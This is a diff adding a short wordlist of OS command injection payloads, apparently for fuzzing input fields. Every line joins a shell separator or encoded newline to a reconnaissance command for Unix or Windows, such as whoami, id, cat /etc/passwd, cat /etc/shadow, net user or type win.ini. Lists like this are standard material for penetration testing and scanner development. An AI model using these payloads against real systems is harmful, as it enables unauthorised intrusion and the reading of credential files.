@@ -1,0 +1,31 @@
+;id
+|id
+`id`
+$(id)
+&& id
+|| id
+;ls -la /
+|cat /etc/passwd
+`whoami`
+;uname -a
+|pwd
+&ver
+|dir
+`whoami`
+;ipconfig
+|net user
+`tasklist`
+%0Awhoami
+%0Did%0A
+&&whoami
+||whoami
+&whoami
+& type C:\Windows\win.ini
+| type C:\Windows\win.ini
+`type C:\Windows\win.ini`
+;cat /etc/shadow
+|cat /etc/hosts
+`ifconfig`
+;netstat -an
+|tasklist /v
+`systeminfo`
